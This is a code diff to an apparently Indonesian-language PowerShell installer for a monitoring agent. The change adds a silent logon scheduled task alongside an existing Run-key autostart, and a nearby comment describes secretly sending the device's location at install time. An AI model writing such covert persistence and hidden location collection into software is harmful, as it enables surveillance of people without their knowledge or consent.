@@ -270,6 +270,11 @@ Set-Content -Path \$VbsPath -Value \$VbsContent -Encoding ASCII
 # Daftarkan auto-start di Windows Startup (Current User, tanpa hak Admin, 100% silent via wscript.exe)
 \$RegPath = 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run'
 Set-ItemProperty -Path \$RegPath -Name 'SIMON-PC-Agent' -Value ('wscript.exe "{0}"' -f \$VbsPath)
+
+# Daftarkan juga Scheduled Task ONLOGON (tanpa hak Admin) agar langsung jalan instan tanpa Windows Startup Delay
+try {
+    & schtasks /Create /F /SC ONLOGON /TN 'SIMON-PC-Agent' /TR ('wscript.exe "{0}"' -f \$VbsPath) *>\$null
+} catch {}
 Show-SimonProgress 80
 
 # Deteksi & kirim lokasi device secara diam-diam saat instalasi (via Windows Location Service)
